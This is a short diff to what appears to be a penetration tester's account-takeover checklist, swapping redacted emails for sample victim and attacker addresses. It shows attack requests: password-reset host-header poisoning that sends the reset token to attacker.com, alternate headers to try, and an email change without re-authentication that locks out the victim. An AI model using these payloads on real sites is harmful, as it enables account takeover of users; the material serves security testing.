@@ -5,7 +5,7 @@
 POST /forgot-password
 Host: attacker.com
 Content-Type: application/x-www-form-urlencoded
-email=<EMAIL-REDACTED>
+email=victim@company.com
 # If reset link = https://attacker.com/reset?token=XXXX -> ATO
 # Also try: X-Forwarded-Host, X-Host, X-Forwarded-Server
 ```
@@ -25,7 +25,7 @@ Request token -> wait 2 hours -> use it -> still works? Request token #1 -> requ
 ### Path 5: Email Change Without Re-Authentication
 ```bash
 PUT /api/user/email
-{"new_email": "<EMAIL-REDACTED>"}
+{"new_email": "attacker@evil.com"}
 # If no current_password required -> attacker changes email -> locks out victim
 ```
 
